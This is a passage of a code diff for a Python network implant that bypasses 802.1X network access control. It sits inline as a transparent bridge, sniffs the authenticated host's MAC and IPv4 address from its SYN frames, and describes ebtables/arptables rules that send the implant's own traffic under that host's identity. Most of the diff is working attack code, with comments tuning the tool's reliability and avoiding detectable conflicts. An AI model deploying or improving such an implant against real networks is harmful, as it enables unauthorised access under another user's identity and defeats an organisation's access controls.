@@ -7,11 +7,22 @@ Technique (inline transparent bridge):
 
 Phase 1 — Passive: bridge forwards all traffic including EAPOL (0x888E)
           so the downstream device stays authenticated.
-Phase 2 — Discovery: sniff traffic on the bridge to learn the downstream
-          device's MAC, IP, and the gateway MAC.
-Phase 3 — Active: apply ebtables/iptables rules so the implant can
-          originate its own traffic using the victim's MAC+IP while
-          still forwarding the victim's real traffic transparently.
+Phase 2 — Discovery: one frame of the downstream device's own traffic
+          names its MAC and its IPv4 address. The gateway is *not* read
+          from the wire: a capture cannot determine the host's netmask,
+          so every test for "which MAC forwards" is defeatable, and the
+          router comes from DHCP option 3 instead.
+Phase 3 — Active: six rules so the implant originates its own traffic
+          under the victim's MAC -- `ebtables snat` outbound,
+          `arptables mangle` for ARP, and two `ebtables dnat` inbound
+          keyed on the implant's **own** address, which DHCP gives it.
+          The bridge keeps its own MAC, so the victim's real traffic is
+          forwarded untouched: measured, 0% packet loss for both, with
+          the router holding one MAC for two addresses. Putting the
+          victim's MAC on the bridge instead -- which this did for
+          thirty commits -- made the kernel deliver the host's frames
+          up the local stack and took the host off the network
+          entirely, at 100% packet loss.
 
 Based on:
   - https://github.com/scipag/nac_bypass
@@ -276,84 +287,6 @@ def _sysctl_value(name: str) -> Optional[str]:
     return value if done.returncode == 0 and value else None
 
 
-def _keep_addr_path(device: str) -> str:
-    """Where the kernel keeps one device's `keep_addr_on_down`.
-
-    A path and **not** a `sysctl` name, because a device name can carry
-    a dot: `sysctl -w net.ipv6.conf.br0.100.keep_addr_on_down=1` is
-    translated to `/proc/sys/net/ipv6/conf/br0/100/keep_addr_on_down`,
-    which does not exist, and `sysctl` answers "cannot stat" with exit
-    1 -- measured. A VLAN interface on the bridge is exactly the device
-    this setting has to be made for, so the dotted form silently did
-    nothing on the one case it was added for. procps also takes a `/`
-    where the name has a dot, which works and is procps'; the file is
-    the kernel's.
-    """
-    return "/proc/sys/net/ipv6/conf/%s/keep_addr_on_down" % device
-
-
-# What `_keep_addr_read` answers for a device that is **not there any
-# more** -- an operator or `systemd-networkd` removing a VLAN child of
-# the bridge between two stops.
-#
-# A separate answer from `None`, because `stop()` treats the two
-# differently and must: a device that is gone carries nothing of this
-# rung's, so it is not residue; a device that is present but whose
-# sysctl could not be *read* may still carry this rung's `1`, and
-# dropping it from the ledger would let the teardown answer "torn down"
-# over a setting it left behind. One `None` for both made the second
-# case report the first, which is the lie the surrounding ledger exists
-# to prevent -- narrowed to an input class rather than removed.
-_GONE = "gone"
-
-
-def _keep_addr_read(device: str) -> Optional[str]:
-    """`keep_addr_on_down` for one device.
-
-    Its value, `_GONE` if the device is not there, or None if it is
-    there and cannot be read.
-
-    So that a setting this sequence raises is put back to what it was
-    rather than to the kernel's default: an operator who had already
-    turned it on is not asking for it to be turned off by a teardown.
-
-    **Three answers and not two.** `ENOENT` is a device that no longer
-    exists, and every other `OSError` -- `EACCES` under
-    `ProtectKernelTunables`, `EINTR`, an I/O error -- is a device that
-    does exist and whose setting this rung may still be holding at 1.
-    The caller cannot tell those apart from one `None`, and `stop()`
-    has to.
-    """
-    try:
-        with open(_keep_addr_path(device), "r") as handle:
-            value = handle.read().strip()
-    except FileNotFoundError:
-        logger.debug("%s is gone", _keep_addr_path(device))
-        return _GONE
-    except NotADirectoryError:
-        # The parent went away, which is the same thing: `/proc/sys/net/
-        # ipv6/conf/<device>/` is a directory per device.
-        logger.debug("%s has no directory any more",
-                     _keep_addr_path(device))
-        return _GONE
-    except OSError as exc:
-        logger.debug("%s could not be read: %s", _keep_addr_path(device), exc)
-        return None
-    return value or None
-
-
-def _keep_addr_write(device: str, value: str) -> bool:
-    """Set one device's `keep_addr_on_down`. Never raises."""
-    try:
-        with open(_keep_addr_path(device), "w") as handle:
-            handle.write("%s\n" % value)
-        return True
-    except OSError as exc:
-        logger.debug("%s could not be written: %s",
-                     _keep_addr_path(device), exc)
-        return False
-
-
 def _run_quiet(cmd: str, timeout: Optional[int] = None) -> bool:
     """One command, swallowing its exit status. Never raises.
 
@@ -615,8 +548,10 @@ class NACBypass:
 
         self.victim_mac: Optional[str] = None
         self.victim_ip: Optional[str] = None
-        self.gateway_mac: Optional[str] = None
-        self.gateway_ip: Optional[str] = None
+        # **No gateway fields.** The capture named one for seven
+        # review rounds and was defeated seven times; the router comes
+        # from DHCP option 3 now, and `_route_taken` is where it is
+        # recorded. See `_discover_from_a_syn`.
         self.implant_mac: Optional[str] = None
 
         self.discovery_timeout = nac_cfg.get("discovery_timeout", 120)
@@ -636,17 +571,29 @@ class NACBypass:
         # `stop()` ends at `_phase = "idle"`, the same phase as "never
         # started".
         self._rewrite_attempted = False
-        # Whether the bridge ever really wore the host's MAC. Never
-        # cleared: see `apply_rewrite_rules`.
-        self._mac_moved = False
+        # Whether this sequence ever really put its rules in, which is
+        # when the switch first sees this implant's frames under the
+        # host's MAC. Never cleared: `main.py`'s deadline writes the one
+        # durable record from it, and `_phase` cannot answer afterwards
+        # -- a refused start and a failed `configure_network` both end
+        # at `"idle"` through `stop()`.
+        self._rules_applied = False
+        # The bridge's own MAC, read once the rules are about to go in:
+        # the address the `ebtables snat` rules rewrite *from*.
+        self._rewrite_from = None
+        # This implant's own IPv4 address, once DHCP has named it: what
+        # the two inbound `dnat` rules match on. Keyed on the address
+        # and not on the host's MAC, so the host's own traffic is never
+        # matched -- see `configure_network`.
+        self._inbound_ip = None
         # One teardown at a time: see `stop`.
         self._teardown_lock = threading.Lock()
         # The address the three `iptables SNAT` rules actually rewrite
         # to, which is **not** always `victim_ip`: `configure_network`
         # may refuse the static pair and take a DHCP lease instead, and
         # then those rules point at an address the bridge does not
-        # hold. See `_snat_rules`.
-        self._snat_ip = None
+        # hold.
+        self._inbound_installed = None
         # What a teardown could not undo, as sentences for whoever
         # recovers the device. Declared here with its siblings rather
         # than created inside `stop()`, so a reader of this list sees
@@ -691,18 +638,15 @@ class NACBypass:
         # its children**, before the sequence raised it, so the teardown
         # leaves each operator's own setting rather than one default for
         # all of them.
-        self._keep_addr_was = None
         # Devices this rung set `keep_addr_on_down=1` on and whose
         # original value it could not read. Kept apart from the ledger
         # above because there is nothing to put back -- see
         # `apply_rewrite_rules` -- only something to name.
-        self._keep_addr_blind = set()
         # The same for `net.bridge.bridge-nf-call-iptables`, which the
         # teardown used to set to 0 whatever it had been.
         self._bridge_nf_was = None
         # And the address the bridge had before this sequence changed it,
         # read out of sysfs at the moment of the change. See `stop()`.
-        self._mac_taken = None
 
     # ── Phase 1: EAPOL forwarding ──
 
@@ -746,13 +690,22 @@ class NACBypass:
     # ── Phase 2: passive discovery ──
 
     def discover_hosts(self) -> bool:
-        """Sniff ARP/IP traffic to learn victim MAC+IP and gateway MAC+IP."""
+        """Learn the downstream host's MAC and IPv4 address from its traffic.
+
+        **Nothing about the gateway is learned here any more.** See
+        `_discover_from_a_syn`: seven review rounds each found a
+        topology that defeated the test deciding which MAC forwards,
+        and the reason is structural -- this capture cannot determine
+        the host's netmask. `configure_network` asks DHCP, which states
+        the router and the mask authoritatively, and tears the sequence
+        down if that fails.
+        """
         logger.info("Phase 2 — discovering hosts (timeout %ds)", self.discovery_timeout)
         self._phase = "discovery"
 
         self.implant_mac = self._get_iface_mac(self.upstream)
 
-        victim_mac, next_hop, next_hop_dests = self._discover_from_a_syn()
+        victim_mac, victim_ip = self._discover_from_a_syn()
         if not victim_mac:
             logger.error("Could not discover downstream device MAC")
             # **And say so in the phase.** `status` reported
@@ -766,42 +719,9 @@ class NACBypass:
             return False
         self.victim_mac = victim_mac
         logger.info("Victim MAC: %s", self.victim_mac)
-
-        # **The next hop the host itself uses, when its own traffic
-        # showed one.** See `_discover_from_a_syn`: the destination MAC
-        # of the host's SYN is the MAC its default route resolves to,
-        # which is an observation. The ARP arm's gateway is whichever
-        # sender ARPed last, which on an access VLAN is a colleague's
-        # desktop as often as the router -- so when there is an observed
-        # next hop, the ARP capture is only asked for *that* MAC's
-        # address and not for a candidate of its own.
-        gw_mac, gw_ip, victim_ip = self._discover_via_arp(
-            next_hop, next_hop_dests)
-        if victim_ip:
-            self.victim_ip = victim_ip
-            logger.info("Victim IP: %s", self.victim_ip)
-        if gw_mac:
-            self.gateway_mac = gw_mac
-            self.gateway_ip = gw_ip
-            # **One reading, and it is a proof.** Two clauses stood
-            # here -- an observed next hop, and "the last ARP sender
-            # that was not the host, which is a guess" -- and the guess
-            # is gone: `_discover_via_arp` reports a gateway only when
-            # the wire proved one. Worse, the "confirmed by the address
-            # that MAC claims for itself" clause fired for a MAC the
-            # same function had just logged as *refused*, because it
-            # tested `gw_mac == next_hop` and the fallback return was
-            # unfiltered. Which proof it was is the line above this one
-            # in the journal.
-            logger.info(
-                "Gateway MAC: %s  IP: %s (proved by this host's own "
-                "traffic -- see the line above for which proof)",
-                self.gateway_mac, self.gateway_ip)
-
-        if not self.victim_ip:
-            logger.warning("Victim IP not found — L3 rewriting will be limited")
-        if not self.gateway_mac:
-            logger.warning("Gateway MAC not found — L2 egress rewriting disabled")
+        self.victim_ip = victim_ip
+        logger.info("Victim IP: %s (the source address of its own traffic)",
+                    self.victim_ip)
 
         self._phase = "discovered"
         return True
@@ -813,406 +733,85 @@ class NACBypass:
 
     def _discover_downstream_mac(self) -> Optional[str]:
         """Capture first TCP SYN on the downstream interface to get the victim MAC."""
-        victim, _next_hop, _dests = self._discover_from_a_syn()
+        victim, _address = self._discover_from_a_syn()
         return victim
 
     def _discover_from_a_syn(self) -> tuple:
-        """`(victim_mac, next_hop_mac)` from one of the host's own SYNs.
+        """`(victim_mac, victim_ip)` from one of the host's own SYNs.
 
-        **The second MAC was thrown away, and it is the one thing on
-        this wire that names the gateway without guessing.** `tcpdump
-        -e` prints `src > dst`, and for a SYN the host sends to anything
-        off its own segment the destination is the **next hop** -- the
-        MAC the host's own default route resolves to. Measured on a real
-        interface:
+        **Both from the same frame, and both authoritative.** `tcpdump
+        -e` prints `src > dst` and then `<src-ip>.<port> >
+        <dst-ip>.<port>`, so one line of the host's own traffic names
+        the MAC it sends from and the IPv4 address it sends from. An IP
+        packet's source address on this segment *is* the address the
+        host uses here -- there is nothing to infer.
 
-            6a:f2:3d:eb:6d:99 > 46:c3:8d:90:99:66, ethertype IPv4
-            (0x0800), length 74: 172.17.0.3.53190 > 1.1.1.1.443:
-            Flags [S], ...
+        **The gateway is not read here, and no longer anywhere.** This
+        used to take the SYN's *destination* MAC as the next hop, and
+        seven review rounds each found a topology that defeated the
+        test which decided whether that MAC forwards: a positional ARP
+        read, a derived `/0`, a SYN-ACK taken for the host's own SYN,
+        no test that the frame had left the segment, "a public address
+        means it left" (false wherever public IPv4 is routed on the
+        access VLAN), "the last address that MAC claimed" (which proxy
+        ARP forges), and finally the two proofs round 58 installed --
+        "two or more distinct destinations" and "owns an address that
+        is none of them". Both of those fall to an ordinary server with
+        an IP alias: Linux's `inet_select_addr` picks the **primary**
+        address for its ARP, so a file server reached on a secondary
+        one states an address that is none of the destinations, and a
+        host talking to two of its service addresses gives two
+        destinations through one MAC. Measured end to end on a real
+        bridge, the file server became the gateway and `ping` through
+        it was 100% packet loss.
 
-        and `ip neigh` on the same host: `172.17.0.1 dev eth0 lladdr
-        46:c3:8d:90:99:66 REACHABLE`, with `default via 172.17.0.1`.
-        The gateway, observed, from a frame this method was already
-        capturing.
+        The reason is structural: ARP and a SYN capture cannot
+        determine the host's **netmask**, and without it "off-segment"
+        is undecidable. So the route and the mask come from the DHCP
+        server, which states them in options 3 and 1 -- the only
+        authoritative answer available to a device on a wire. See
+        `configure_network`.
 
-        Why it matters: `_discover_via_arp`'s gateway arm takes
-        *whichever sender ARPed last* that is not the host, and on an
-        access VLAN every workstation's requests are broadcast and reach
-        the tap. So the rung's default route could be pointed at a
-        colleague's desktop -- and in the ordinary same-subnet case `ip
-        route replace default via <a workstation>` **succeeds**, so
-        `_route_taken` is set, the phase is `active`, the trigger
-        records a take, and every packet sent under the authenticated
-        host's identity goes to a workstation's MAC and dies. The
-        one-shot spent on a default route pointing at a printer.
-
-        **The direction is the capture's, because the frame cannot say
-        it.** This docstring used to claim the destination was "refused
-        when it is ... the host itself -- the last being a SYN
-        *towards* the host rather than from it", and the code refused
-        `destination == source`, which is a different test and never
-        that one. There was no direction test at all, and `victim_mac`
-        is not known yet here, so there could not be: the reader
-        attributed `macs[0]` to the host unconditionally.
-
-        Two things the capture now says instead, each measured on a
-        real bridge with the two sides in network namespaces:
-
-          * `-Q in` -- frames **arriving** on the downstream port, which
-            are the ones the host's side sent. A SYN from outside
-            *towards* the host is forwarded *out* of that port, so it is
-            excluded: measured, 1 frame for the host's own SYN and 0 for
-            one addressed to it. The filter primitive `inbound` is not
-            the same thing and did not match the host's own frame at
-            all -- also measured, so the flag and not the keyword.
-          * `tcp[13] & 18 == 2` -- SYN and **not** ACK. The shipped
-            `tcp[13] & 2 != 0` matched a SYN-**ACK** too, and with `-c
-            1` taking whichever frame came first that is every
-            *response* to every connection the host makes. Measured
-            against a crafted pcap: the old filter matched 2 of 2
-            frames, the new one 1 of 2, and the one it keeps is the
-            SYN.
-
-        What the old pair cost: for an inbound frame the two identities
-        came out exactly swapped, so the bridge took the **default
-        gateway's** MAC and IPv4 address and pointed the device's only
-        default route at the authenticated workstation. The same
-        outcome round 52 called Critical for `_discover_via_arp`,
-        through the reader written to replace it.
-
-        The destination is still refused when it is the broadcast
-        address, this implant, the sender itself, or any group address.
-
-        None for the next hop when the capture showed nothing usable.
-        That is not a failure: `discover_hosts` then falls back to the
-        ARP arm and says in its log that the gateway is the last sender
-        and not an observed next hop, and `configure_network` refuses a
-        netmask derived from an address off the segment.
+        **And the address is not read from ARP.** `tell <x>` was taken
+        as "the sender's own address by definition"; Linux's default
+        `arp_announce = 0` is documented as "use any local address,
+        configured on any interface", so it routinely carries an
+        address from a different NIC and a different subnet --
+        measured, `192.168.50.5` from a `dummy0` while the host's
+        address on this segment was `10.20.3.57`.
         """
-        # **A tagged SYN matches, and an earlier version of this
-        # comment said it does not.** It claimed `tcp[13]`'s fixed
-        # offset meant a trunk port's 802.1Q tag shifted every header,
-        # so the rung would simply refuse there. Measured on a veth
-        # with twelve frames: the three tagged IPv4 SYNs matched
-        # alongside the three untagged ones, because Linux hands
-        # libpcap the de-tagged frame -- tcpdump re-prints the tag,
-        # which is what made the claim look true in a capture. So this
-        # filter works on a trunk port as well as an access port, and
-        # an operator who read that comment was told the rung is inert
-        # on a trunk when it is not.
-        #
-        # What the filter really cannot see is **IPv6**: the compiled
-        # program tests `0x800` and has no check for `0x86dd`, and the
-        # three IPv6 SYNs in that measurement were not captured. A
-        # host that speaks only IPv6 therefore yields no victim MAC and
-        # `discover_hosts` refuses, which is the safe direction and the
-        # one this comment can honestly claim.
         r = _run(
             f"timeout {min(self.discovery_timeout, 30)} "
             f"tcpdump -Q in -i {self.downstream} -c 10 -e -nn "
             f"'tcp[13] & 18 == 2'",
             check=False,
         )
-        output = r.stdout + r.stderr
-        victim = next_hop = None
-        next_hop_dests = []
+        output = (r.stdout or "") + (r.stderr or "")
+
         for line in output.splitlines():
             macs = [mac.lower() for mac in re.findall(
                 r"([0-9a-f]{2}(?::[0-9a-f]{2}){5})", line, re.I)]
-            if len(macs) < 2:
+            if not macs:
                 continue
-            source, destination = macs[0], macs[1]
+            source = macs[0]
             if (source in ("ff:ff:ff:ff:ff:ff", self.implant_mac)
                     or _is_group_mac(source)):
-                # A group **source** is nobody's frame either, and the
-                # guard was on the destination alone: measured, a line
-                # with `33:33:00:00:00:16` as the sender came back with
-                # that address as the host.
+                # A group **source** is nobody's frame: measured, a
+                # line with `33:33:00:00:00:16` as the sender came back
+                # with that address as the host.
                 continue
-            if victim is None:
-                victim = source
-            if source != victim:
-                # The host's MAC comes from the first frame it sent;
-                # later lines are only read for a next hop, and only
-                # the host's own frames can name one.
-                continue
-            if (destination in ("ff:ff:ff:ff:ff:ff", self.implant_mac,
-                                source)
-                    or _is_group_mac(destination)):
-                continue
-            # **The destination this MAC was addressed for**, which is
-            # what makes the difference between a router and a peer --
-            # and that question is settled in `_discover_via_arp`,
-            # against what the MAC claims for itself. A heuristic on the
-            # address alone stood here and was unsound: see the second
-            # pass there.
-            #
-            # Ten frames and not one, because the first connection a
-            # host makes in a window is as likely to be local as not,
-            # and a reader that gives up after it would fall back to
-            # the ARP guess far more often than it needs to. `timeout`
-            # still bounds the capture.
             addresses = re.findall(
                 r"(\d{1,3}(?:\.\d{1,3}){3})\.\d+ > "
                 r"(\d{1,3}(?:\.\d{1,3}){3})\.\d+", line)
             if not addresses:
+                # A line whose addresses could not be read names a MAC
+                # and nothing to go with it. The next frame may.
                 continue
-            # **Every destination this MAC was addressed for**, not just
-            # the first. One of the two proofs in `_discover_via_arp` is
-            # that the same MAC carried the host's traffic to two or
-            # more *distinct* addresses -- a router is the next hop for
-            # everything off-segment, a peer only for itself -- and a
-            # reader that stopped at the first frame could never see it.
-            # The first candidate still wins: the host's own default
-            # route produced it.
-            if next_hop is None:
-                next_hop = destination
-            if destination == next_hop:
-                dest = addresses[0][1]
-                if dest not in next_hop_dests:
-                    next_hop_dests.append(dest)
-        # **No "any MAC in the output" fallback.** One stood here for
-        # "a line shape the pair-wise read does not recognise", and
-        # there is no such shape: `tcpdump -e` prints `src > dst` for
-        # every frame, so a line with exactly one MAC is not a frame at
-        # all. What the fallback did instead was accept what the
-        # careful read had just refused -- a group sender's destination,
-        # a group address on its own, the destination of a frame this
-        # implant sent -- each measured, and each of them a MAC the
-        # bridge would then be told to wear. Its removal costs nothing
-        # a real capture produces and `discover_hosts` refuses an
-        # unknown host, which is the safe direction.
-        return victim, next_hop, next_hop_dests
-
-    def _discover_via_arp(self, next_hop: Optional[str] = None,
-                          next_hop_dests: Optional[list] = None) -> tuple:
-        """Sniff ARP on the bridge to learn gateway and victim IPs.
-
-        `next_hop` and `next_hop_dests` come from
-        `_discover_from_a_syn`: the MAC the host addressed, and every
-        destination it was addressed for. **Only that MAC can become
-        the gateway, and only when the second pass below proves it
-        forwards** -- see there. Without a `next_hop` there is no
-        candidate and no gateway is reported at all.
-
-        An earlier form of this docstring said "only that MAC's frames
-        may set the gateway" while the function's fallback return was
-        unfiltered, so the sentence was false and `discover_hosts`
-        trusted it: its log said "confirmed by the address that MAC
-        claims for itself" because `gw_mac == next_hop`, over a reading
-        this same function had logged as *refused*. Measured in one
-        run on a real bridge, both lines about the same MAC.
-
-        What the fallback did is worth keeping on record: it took
-        whichever sender ARPed last that was not the host, and on an
-        access VLAN every workstation's requests are broadcast and
-        reach the tap. Measured, with the real router at `10.20.0.1`:
-        four real-shaped lines from a switched access VLAN answered
-        `gateway_ip 10.20.2.199` -- a workstation. In the same-subnet
-        case `ip route replace default via <workstation>` **succeeds**,
-        so the rung recorded a take and every packet sent under the
-        host's identity went to a desktop's MAC and died.
-
-        **Each address is taken from the frame's *sender*, not from its
-        position in the line.** This read `ips_in_line[-1]` for the
-        victim and `ips_in_line[0]` for the gateway, and then attributed
-        them to whichever MAC appeared anywhere in the same line -- so
-        every shape but an ordinary broadcast request poisoned one of
-        the two. Measured against real `tcpdump` text from a real
-        bridge, with the host at `10.20.3.57` and the gateway at
-        `10.20.0.1`:
-
-          * a **Reply** prints `<src> > <dst>, ... Reply <sender-ip>
-            is-at <sender-mac>`, so the victim's MAC is the
-            *destination* and `ips[-1]` is the replier's address --
-            `victim_ip` became the **gateway's**;
-          * a **gateway Request** prints `who-has <target> tell
-            <sender>`, so `ips[0]` is the target -- `gateway_ip` became
-            the **victim's**;
-          * an RFC 5227 duplicate-address probe sends `tell 0.0.0.0`,
-            and `_is_ipv4("0.0.0.0")` is True, so `victim_ip` became
-            `0.0.0.0`.
-
-        The answer measured on that text was
-        `victim_ip='0.0.0.0' gateway_ip='10.20.3.57'` -- both wrong.
-
-        **Why that matters more here than anywhere else in this file.**
-        Rung 4 is the one-shot irreversible move. With the gateway's
-        address as `victim_ip` the sequence puts the **router's** IPv4
-        address on an 802.1X port under the authenticated host's MAC and
-        sources every packet from it: a duplicate-address conflict with
-        the default gateway, which is the loudest event this device can
-        produce -- and the channel the rung exists to restore is not
-        restored. `status`, the install's log line and
-        `trigger.taken(..., started=True)` all recorded it as a success,
-        and the one-shot means nothing was left to try. Measured end to
-        end on a real bridge with real `dnsmasq`: `br0` carried
-        `inet 10.20.0.1/24` and the SNAT rule read
-        `--to-source 10.20.0.1:61000-62000`.
-
-        So: the source MAC is `macs_in_line[0]`, because `tcpdump -e`
-        prints `src > dst`; the sender's address is `ips[0]` in a Reply
-        and `ips[-1]` in a Request; and `0.0.0.0` is refused by name,
-        because a probe is not an address claim.
-        """
-        r = _run(
-            f"timeout {min(self.discovery_timeout, 60)} "
-            f"tcpdump -i {self.bridge} -c 20 -e -nn arp",
-            check=False,
-        )
-        output = r.stdout + r.stderr
-
-        # What each MAC claims, split by **how** it claimed it: a
-        # request's `tell` is the sender's own address, a reply's is
-        # whatever that MAC answers for. The second pass needs the
-        # difference, because a router doing proxy ARP answers for
-        # addresses it does not own.
-        owns = {}
-        answers_for = {}
-
-        for line in output.splitlines():
-            # ARP reply: "aa:bb:cc:dd:ee:ff > 11:22:33:44:55:66, ... is-at aa:bb:cc:dd:ee:ff"
-            # ARP request: "aa:bb:cc:dd:ee:ff > ff:ff:ff:ff:ff:ff, ... who-has X.X.X.X tell Y.Y.Y.Y"
-            macs_in_line = re.findall(r"([0-9a-f]{2}(?::[0-9a-f]{2}){5})", line, re.I)
-            ips_in_line = re.findall(r"(\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3})", line)
-            if not macs_in_line or not ips_in_line:
+            address = addresses[0][0]
+            if not _is_ipv4(address) or address == "0.0.0.0":
                 continue
-            source = macs_in_line[0].lower()
-            # **The last address is the sender's in both shapes**, and
-            # that is a fact about `tcpdump`'s output rather than a
-            # convenience: `who-has <target> tell <sender>` ends with
-            # the sender, and `Reply <sender-ip> is-at <sender-mac>`
-            # carries only **one** address, so its first is also its
-            # last. A `" is-at " in line` special case stood here and
-            # was dead code -- the mutation that removed it survived,
-            # which is how it was found.
-            sender = ips_in_line[-1]
-            if not _is_ipv4(sender) or sender == "0.0.0.0":
-                # A duplicate-address probe claims nothing.
-                continue
-            # **A request's `tell <x>` is the sender's own address; a
-            # reply's is not.** `who-has <target> tell <sender>` can
-            # only carry the sender's own address. `Reply <ip> is-at
-            # <mac>` carries whatever that MAC is *answering for*, and
-            # a router doing proxy ARP answers for addresses it does
-            # not own. Keeping one address per MAC -- and the **last**
-            # one at that -- conflated the two, and that is how a
-            # proxy-ARPing router came back as a peer.
-            if " is-at " in line:
-                answers_for.setdefault(source, set()).add(sender)
-            else:
-                owns.setdefault(source, set()).add(sender)
-
-        # ── the host's own address, under the same discipline ──
-        #
-        # It used to be whichever address the host's last ARP frame
-        # carried, reply or request alike. A workstation running a VM
-        # bridge or a container runtime proxy-ARPs too, and then one of
-        # its replies names an address belonging to something behind
-        # it: taken as `victim_ip`, this implant would claim a third
-        # machine's address under the host's MAC, which is a
-        # duplicate-address conflict nobody asked for and the SNAT
-        # rules then rewrite every packet to it.
-        #
-        # A request's `tell` is its own address by definition, so that
-        # comes first. A reply counts only when the whole window shows
-        # that MAC answering for **exactly one** address: a machine
-        # answering for itself looks like that, a proxying one does not.
-        victim_ip = None
-        if self.victim_mac:
-            mine = sorted(owns.get(self.victim_mac) or set())
-            if mine:
-                victim_ip = mine[0]
-            else:
-                answered = sorted(answers_for.get(self.victim_mac) or set())
-                if len(answered) == 1:
-                    victim_ip = answered[0]
-                elif answered:
-                    logger.info(
-                        "nac_bypass: the host answered ARP for %d different "
-                        "addresses and stated none of its own, so which is "
-                        "the host's cannot be told from the wire; DHCP is "
-                        "asked for an address instead", len(answered))
-
-        # ── second pass: has the wire **proved** a gateway? ──
-        #
-        # **Proof or nothing. There is no guess left in this method.**
-        # Seven rounds of this review found a Critical here, every one
-        # of them the same shape: a discriminator that was right for the
-        # topologies measured and wrong for the next one found. ARP plus
-        # one SYN capture cannot identify a default gateway in general,
-        # so this stops trying. What it can do is *prove* one, and
-        # whatever it cannot prove it does not report -- `gateway_ip`
-        # stays None, `configure_network` takes the DHCP arm, and the
-        # server states the router in option 3, which is the only
-        # authoritative answer available to this device. If DHCP fails
-        # too, `configure_network` answers False and `_run_sequence`
-        # tears the sequence down rather than recording a take.
-        #
-        # The guess this replaces was "whichever sender ARPed last that
-        # is not the host". Measured, it put the implant's only default
-        # route on a colleague's workstation: 100% packet loss, the
-        # one-shot spent, the switch having seen the authenticated
-        # host's MAC move, and the restore armed to repeat it at every
-        # boot.
-        #
-        # Two proofs, either sufficient:
-        #
-        #  1. **It forwarded for more than one destination.** A router
-        #     is the next hop for everything off-segment; a peer is the
-        #     destination only for traffic to itself. So the same MAC
-        #     appearing as the destination of the host's SYNs to two or
-        #     more *distinct* addresses is forwarding, and no ARP is
-        #     needed to see it.
-        #  2. **It owns an address that is none of those it was
-        #     addressed for.** A request's `tell <x>` can only be the
-        #     sender's own address, so this is read from requests and
-        #     never from replies -- which is exactly where the previous
-        #     shape failed: a router doing proxy ARP *replies* for the
-        #     address it is proxying, and that reply looked like a
-        #     peer's claim to its own address. Measured on a real
-        #     bridge with `net.ipv4.conf.r0.proxy_arp=1`: the router
-        #     sent `Request who-has <host> tell 129.13.5.1` and `Reply
-        #     129.13.5.99 is-at <router>`, and keeping the last claim
-        #     threw the first away.
-        #
-        # Anything else is unproven and said so in the log, because an
-        # operator reading a DHCP arm needs to know the static one was
-        # not merely absent but refused.
-        if next_hop is None:
-            return None, None, victim_ip
-        for_many = len(next_hop_dests or ()) > 1
-        own = sorted((owns.get(next_hop) or set())
-                     - set(next_hop_dests or ()))
-        if for_many:
-            # **The address still has to be owned, or there is none.**
-            # An `answers_for` fallback stood here and was the same
-            # mistake one layer down: a proxy-ARPing router *replies*
-            # for addresses it does not own, so taking one of those as
-            # the gateway's address installs `default via <an address
-            # somewhere else on the network>`. A MAC proven to forward
-            # is enough for the L2 rewrite; the L3 address, if the wire
-            # does not state it, comes from DHCP.
-            logger.info(
-                "nac_bypass: %s carried this host's traffic to %d "
-                "different destinations, so it forwards -- %s",
-                next_hop, len(next_hop_dests),
-                ("and it owns %s" % own[0]) if own else
-                "and it stated no address of its own, so DHCP is asked "
-                "for the route")
-            return next_hop, own[0] if own else None, victim_ip
-        if own:
-            logger.info(
-                "nac_bypass: %s owns %s, which is none of the addresses "
-                "the host's own SYN was sent to, so it is forwarding "
-                "rather than answering for itself", next_hop, own[0])
-            return next_hop, own[0], victim_ip
-        logger.info(
-            "nac_bypass: the wire did not prove %s is a next hop -- it "
-            "carried this host's traffic to one address and stated no "
-            "address of its own -- so no gateway is reported and DHCP is "
-            "asked instead", next_hop)
-        return None, None, victim_ip
+            return source, address
+        return None, None
 
     # ── Phase 3: active bypass ──
 
@@ -1511,280 +1110,135 @@ class NACBypass:
         # window is the ordinary climb and not a corner.
         if not self._running:
             logger.info(
-                "NAC bypass was stopped before the bridge took %s, so no "
-                "address was changed and everything this sequence "
-                "installed is being torn down", self.victim_mac)
+                "NAC bypass was stopped before any rewrite rule went in, "
+                "so nothing was changed and everything this sequence "
+                "installed is being torn down")
             self.stop()
             return False
-        # **And the address the bridge actually has**, read out of sysfs
-        # immediately before it is changed, because that is the only
-        # thing that can put it back. `stop()` used to write
-        # `implant_mac` -- the *upstream NIC's* address -- and a Linux
-        # bridge takes the **lowest** of its ports' addresses, so on a
-        # device whose downstream NIC is the lower one the teardown
-        # invented an address the bridge had never had. On the rung-4
-        # refusal path, which never changes the MAC at all, that made the
-        # teardown the thing that put a second address on an 802.1X port:
-        # this page's own definition of a NAC violation, produced by the
-        # refusal meant to avoid one. `_bridge_mac` is the reader round
-        # nine added for exactly this fact, and it sat eighty lines above
-        # unconsulted.
-        self._mac_taken = self._bridge_mac()
-        # **And the default route, before the bounce that deletes it.**
-        # `ip link set <bridge> down` removes every route whose device is
-        # the bridge -- measured -- so reading this in
-        # `configure_network`, three commands later, could never hold the
-        # one route it exists to put back: it caught an unrelated route
-        # through another interface and left the device with no way off
-        # the box on every path that does not install a replacement.
-        # **Merged, not assigned**, which is the reading
-        # `configure_network` three screens down already takes: a legs
-        # list the *previous* `stop()` could not replay is the one
-        # record of an operator's -- or the host's -- lost default
-        # route, and assigning here dropped it, so the next teardown
-        # would not even name it. Measured: after a failed stop the
-        # ledger held one leg and a second `apply_rewrite_rules` left
-        # it empty.
-        self._adopt_displaced("apply_rewrite_rules")
-        # **And the IPv6 addresses of the bridge and of every device that
-        # goes down with it**, which `ip link set <bridge> down` drops:
-        # `keep_addr_on_down` defaults to 0, so a static IPv6 management
-        # address was gone after one bounce with nothing able to put it
-        # back -- the same harm this page names for an `ip addr flush`.
-        #
-        # **Every device and not only the bridge**, because the reader
-        # above exists for exactly that distinction and this line did not
-        # use it: a VLAN interface on the bridge goes down with its
-        # parent, so `br0.100`'s global address and its connected route
-        # were destroyed by one rung-4 attempt -- including a *refused*
-        # one, and again at every boot through the restore. Measured on a
-        # real kernel. The connected route is deliberately not in the
-        # ledger above ("the kernel re-adds it when the address comes
-        # back"), and the address did not come back, so nothing could.
-        #
-        # Set to 1 for the length of the sequence and put back to
-        # whatever each one was by `stop()`.
-        # **Merged, not assigned** -- the ruling twenty lines above, in
-        # this same function, applied to its sibling. A second climb
-        # re-reads `keep_addr_on_down` and the first climb has already
-        # written 1 there, so an assignment records **this rung's own
-        # value as the operator's**: the next stop writes 1 back, `left`
-        # is empty, `_teardown_left` is empty and the log says "bridge
-        # transparent" over a static IPv6 address on a VLAN child that
-        # now survives a link bounce it must not, for good. Measured on
-        # a real bridge across two climbs and two stops -- and that is
